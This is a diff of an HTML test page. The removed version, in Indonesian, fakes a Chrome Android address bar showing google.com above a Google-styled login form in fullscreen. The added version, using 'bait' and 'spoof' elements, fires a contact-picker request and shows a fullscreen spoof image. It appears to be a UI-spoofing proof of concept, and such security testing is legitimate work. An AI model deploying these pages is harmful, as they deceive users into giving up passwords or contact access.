@@ -1,419 +1,53 @@
-<!DOCTYPE html>
-<html lang="id">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-<title>Simulasi Chrome Android - Form Login</title>
-<style>
-  * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
-  html, body {
-    margin: 0; padding: 0; height: 100%;
-    font-family: Roboto, -apple-system, Arial, sans-serif;
-    background: #ffffff;
-    color: #202124;
-    overflow: hidden;
-  }
-
-  /* ===== Layar awal ===== */
-  #startScreen {
-    height: 100vh;
-    display: flex; flex-direction: column;
-    align-items: center; justify-content: center;
-    padding: 24px; text-align: center;
-    background: #1a1a2e; color: #fff;
-  }
-  #startScreen h1 { font-size: 22px; margin-bottom: 10px; }
-  #startScreen p { color: #aaa; font-size: 14px; margin-bottom: 28px; line-height: 1.5; }
-  #startBtn {
-    padding: 16px 36px; background: #1877f2; color: #fff;
-    border: none; border-radius: 10px;
-    font-size: 17px; font-weight: bold; cursor: pointer;
-    width: 100%; max-width: 320px;
-  }
-  #startBtn:active { background: #166fe0; }
-
-  /* ===== Layar fullscreen ===== */
-  #fullscreenLogin {
-    display: none;
-    position: fixed; inset: 0;
-    width: 100vw; height: 100vh;
-    background: #ffffff;
-    z-index: 100;
-    flex-direction: column;
-    overflow: hidden;
-  }
-  #fullscreenLogin.active { display: flex; }
-
-  /* ===== TOP BAR: SIMULASI ADDRESS BAR CHROME ANDROID ===== */
-  .chrome-top-bar {
-    display: flex;
-    align-items: center;
-    padding: 12px 12px 10px 12px;
-    background: #ffffff;
-    border-bottom: 1px solid #e8eaed;
-    gap: 8px;
-    flex-shrink: 0;
-  }
-
-  /* Ikon Home kiri (diperkecil) */
-  .nav-home {
-    width: 30px;
-    height: 30px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    flex-shrink: 0;
-  }
-  .nav-home svg {
-    width: 21px;
-    height: 21px;
-  }
-
-  /* Pil address bar tengah */
-  .address-pill {
-    flex: 1;
-    display: flex;
-    align-items: center;
-    background: #f1f3f4;
-    border-radius: 999px;
-    padding: 7px 14px 7px 14px;
-    gap: 8px;
-    min-width: 0;
-    height: 40px;
-  }
-
-  /* Ikon pengaturan situs di kiri pil */
-  .pill-settings-icon {
-    width: 19px;
-    height: 19px;
-    flex-shrink: 0;
-  }
-
-  /* Teks URL */
-  .address-text {
-    flex: 1;
-    font-size: 16px;
-    color: #202124;
-    white-space: nowrap;
-    overflow: hidden;
-    text-overflow: ellipsis;
-    font-weight: 400;
-    letter-spacing: -0.2px;
-  }
-
-  /* Badge tab (14) DI LUAR pil, diperkecil */
-  .tab-badge {
-    flex-shrink: 0;
-    min-width: 21px;
-    height: 21px;
-    padding: 0 4px;
-    border: 1.8px solid #202124;
-    border-radius: 6px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    font-size: 11.5px;
-    font-weight: 700;
-    color: #202124;
-    line-height: 1;
-    background: transparent;
-  }
-
-  /* Ikon titik tiga di kanan (diperkecil) */
-  .nav-menu {
-    width: 30px;
-    height: 30px;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    flex-shrink: 0;
-  }
-  .nav-menu svg {
-    width: 18px;
-    height: 18px;
-  }
-
-  /* ===== Konten Form Login ===== */
-  .login-content {
-    flex: 1;
-    overflow-y: auto;
-    padding: 28px 20px 20px;
-    -webkit-overflow-scrolling: touch;
-  }
-
-  .login-card {
-    max-width: 400px;
-    margin: 0 auto;
-  }
-  .login-card h2 {
-    margin: 0 0 10px;
-    font-size: 26px;
-    color: #202124;
-    font-weight: 400;
-  }
-  .login-card p.hint {
-    margin: 0 0 28px;
-    font-size: 15px;
-    color: #5f6368;
-    line-height: 1.45;
-  }
-  .field { margin-bottom: 20px; }
-  .field label {
-    display: block;
-    font-size: 14px;
-    margin-bottom: 8px;
-    color: #5f6368;
-  }
-  .field input {
-    width: 100%;
-    padding: 15px 14px;
-    border: 1px solid #dadce0;
-    border-radius: 8px;
-    font-size: 16px;
-    outline: none;
-    background: #fff;
-    color: #202124;
-  }
-  .field input::placeholder { color: #80868b; }
-  .field input:focus {
-    border-color: #1a73e8;
-    box-shadow: 0 0 0 1.5px #1a73e8;
-  }
-  .btn {
-    width: 100%;
-    padding: 15px;
-    background: #1a73e8;
-    color: #fff;
-    border: none;
-    border-radius: 999px;
-    font-size: 16px;
-    font-weight: 500;
-    cursor: pointer;
-    margin-top: 12px;
-  }
-  .btn:active { background: #1558b0; }
-
-  /* Input tersembunyi untuk memicu keyboard Android */
-  #hiddenInput {
-    position: absolute;
-    opacity: 0;
-    width: 1px; height: 1px;
-    font-size: 16px;
-    border: none;
-    outline: none;
-    background: transparent;
-    caret-color: transparent;
-  }
-
-  /* ===== Overlay konfirmasi ===== */
-  #confirmOverlay {
-    display: none;
-    position: fixed; inset: 0;
-    width: 100vw; height: 100vh;
-    background: rgba(0,0,0,0.85);
-    z-index: 9999;
-    align-items: center; justify-content: center;
-    opacity: 0;
-    transition: opacity 0.25s ease;
-  }
-  #confirmOverlay.active { display: flex; }
-  #confirmOverlay.visible { opacity: 1; }
-
-  .confirm-box {
-    background: #fff;
-    color: #1a1a1a;
-    border-radius: 12px;
-    padding: 28px 24px;
-    max-width: 340px;
-    width: 90%;
-    text-align: center;
-    box-shadow: 0 10px 40px rgba(0,0,0,0.4);
-  }
-  .confirm-box h3 { margin: 0 0 10px; font-size: 20px; }
-  .confirm-box p { margin: 0 0 20px; font-size: 14px; color: #555; line-height: 1.5; }
-  .confirm-box .btn { margin-top: 0; border-radius: 8px; }
-  .confirm-box .btn.secondary {
-    background: #e4e6eb;
-    color: #1a1a1a;
-    margin-top: 10px;
-  }
-</style>
-</head>
-<body>
-
-<!-- ===== LAYAR AWAL ===== -->
-<div id="startScreen">
-  <h1>Simulasi Chrome Android</h1>
-  <p>Klik tombol di bawah untuk masuk fullscreen dan memunculkan form login.</p>
-  <button id="startBtn">Masuk Fullscreen</button>
-</div>
-
-<!-- ===== LAYAR FULLSCREEN ===== -->
-<div id="fullscreenLogin">
-
-  <!-- ADDRESS BAR SIMULASI DI ATAS -->
-  <div class="chrome-top-bar">
-    <!-- Ikon Home -->
-    <div class="nav-home">
-      <svg viewBox="0 0 24 24" fill="none">
-        <path d="M12 3.5L4 10V20H9.5V14H14.5V20H20V10L12 3.5Z"
-              stroke="#202124" stroke-width="2" stroke-linejoin="round"/>
-      </svg>
-    </div>
-
-    <!-- Pil Address Bar (tanpa badge 14 di dalam) -->
-    <div class="address-pill">
-      <!-- Ikon tune/settings -->
-      <svg class="pill-settings-icon" viewBox="0 0 24 24" fill="none">
-        <path d="M4 7H12M16 7H20M4 17H8M12 17H20"
-              stroke="#202124" stroke-width="2" stroke-linecap="round"/>
-        <circle cx="14" cy="7" r="2" stroke="#202124" stroke-width="2"/>
-        <circle cx="10" cy="17" r="2" stroke="#202124" stroke-width="2"/>
-      </svg>
-
-      <!-- URL -->
-      <span class="address-text">google.com</span>
-    </div>
-
-    <!-- Badge tab 14 di luar pil (lebih kecil) -->
-    <div class="tab-badge">14</div>
-
-    <!-- Ikon titik tiga -->
-    <div class="nav-menu">
-      <svg viewBox="0 0 24 24" fill="#202124">
-        <circle cx="12" cy="5" r="2"/>
-        <circle cx="12" cy="12" r="2"/>
-        <circle cx="12" cy="19" r="2"/>
-      </svg>
-    </div>
-  </div>
-
-  <!-- FORM LOGIN -->
-  <div class="login-content">
-    <div class="login-card">
-      <h2>Masuk</h2>
-      <p class="hint">Gunakan akun Google Anda untuk melanjutkan.</p>
-
-      <div class="field">
-        <label>Email atau nomor telepon</label>
-        <input id="emailField" type="text" placeholder="Email atau nomor telepon"
-               autocomplete="off" autocorrect="off"
-               autocapitalize="off" spellcheck="false">
-      </div>
-
-      <div class="field">
-        <label>Kata sandi</label>
-        <input id="passwordField" type="password" placeholder="Kata sandi"
-               autocomplete="off">
-      </div>
-
-      <button class="btn" id="loginBtn">Berikutnya</button>
-    </div>
-  </div>
-
-  <!-- Input tersembunyi untuk memicu keyboard Android -->
-  <input id="hiddenInput" type="text" inputmode="text"
-         autocomplete="off" autocorrect="off"
-         autocapitalize="off" spellcheck="false"
-         enterkeyhint="go">
-</div>
-
-<!-- ===== OVERLAY KONFIRMASI ===== -->
-<div id="confirmOverlay">
-  <div class="confirm-box">
-    <h3>✅ Konfirmasi</h3>
-    <p>Tombol Enter/Go ditekan dari keyboard Android.<br>Ini adalah simulasi — tidak ada data yang dikirim.</p>
-    <button class="btn" id="confirmOk">OK</button>
-    <button class="btn secondary" id="confirmClose">Tutup</button>
-  </div>
-</div>
-
-<script>
-  let fullscreenActive = false;
-  let overlayOpen = false;
-  const hiddenInput = document.getElementById('hiddenInput');
-
-  document.getElementById('startBtn').addEventListener('click', () => {
-    const el = document.documentElement;
-    if (el.requestFullscreen) {
-      el.requestFullscreen().catch(() => {});
-    } else if (el.webkitRequestFullscreen) {
-      el.webkitRequestFullscreen();
-    }
-
-    document.getElementById('startScreen').style.display = 'none';
-    document.getElementById('fullscreenLogin').classList.add('active');
-    fullscreenActive = true;
-
-    hiddenInput.focus();
-  });
-
-  function handleEnter(e) {
-    if (e.key === 'Enter' || e.keyCode === 13) {
-      e.preventDefault();
-      if (fullscreenActive && !overlayOpen) openConfirm();
-    }
-  }
-  hiddenInput.addEventListener('keydown', handleEnter);
-  hiddenInput.addEventListener('keypress', handleEnter);
-  hiddenInput.addEventListener('input', (e) => {
-    if (e.inputType === 'insertLineBreak' && fullscreenActive && !overlayOpen) {
-      openConfirm();
-    }
-  });
-
-  document.getElementById('loginBtn').addEventListener('click', () => {
-    if (!overlayOpen) openConfirm();
-  });
-
-  function openConfirm() {
-    overlayOpen = true;
-    hiddenInput.blur();
-    const overlay = document.getElementById('confirmOverlay');
-    overlay.classList.add('active');
-    requestAnimationFrame(() => overlay.classList.add('visible'));
-  }
-
-  function closeConfirm() {
-    overlayOpen = false;
-    const overlay = document.getElementById('confirmOverlay');
-    overlay.classList.remove('visible');
-    setTimeout(() => overlay.classList.remove('active'), 250);
-  }
-
-  document.getElementById('confirmOk').addEventListener('click', closeConfirm);
-  document.getElementById('confirmClose').addEventListener('click', closeConfirm);
-
-  document.addEventListener('keydown', (e) => {
-    if (e.key === 'Escape') {
-      if (overlayOpen) {
-        closeConfirm();
-      } else if (fullscreenActive) {
-        exitFullscreen();
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, user-scalable=no"
+    />
+    <title>tester</title>
+    <style>
+      body {
+        margin: 0;
+        padding: 0;
+        background: #fff;
+        text-align: center;
+        font-family: sans-serif;
       }
-    }
-  });
+      #spoof {
+        display: none;
+        width: 100vw;
+        height: 100vh;
+        object-fit: cover;
+      }
+      #bait {
+        margin-top: 30vh;
+      }
+      button {
+        padding: 15px 30px;
+        font-size: 18px;
+        cursor: pointer;
+      }
+    </style>
+  </head>
+  <body>
+    <img id="spoof" src="spoof.png" alt="spoof" />
 
-  function exitFullscreen() {
-    if (document.fullscreenElement) {
-      document.exitFullscreen().catch(() => {});
-    }
-    if (overlayOpen) closeConfirm();
-    document.getElementById('fullscreenLogin').classList.remove('active');
-    document.getElementById('startScreen').style.display = 'flex';
-    fullscreenActive = false;
-    hiddenInput.blur();
-  }
+    <div id="bait">
+      <h2>click button below</h2>
+      <button id="btn">click me</button>
+    </div>
 
-  document.addEventListener('fullscreenchange', () => {
-    if (!document.fullscreenElement && fullscreenActive) {
-      document.getElementById('fullscreenLogin').classList.remove('active');
-      document.getElementById('startScreen').style.display = 'flex';
-      fullscreenActive = false;
-      if (overlayOpen) closeConfirm();
-      hiddenInput.blur();
-    }
-  });
-</script>
-</body>
+    <script>
+      document.getElementById("btn").addEventListener("click", () => {
+        navigator.contacts.select(["name"]).catch(() => {});
+
+        document.getElementById("bait").style.display = "none";
+        document.getElementById("spoof").style.display = "block";
+
+        document.documentElement.requestFullscreen().catch(() => {});
+      });
+    </script>
+  </body>
 </html>
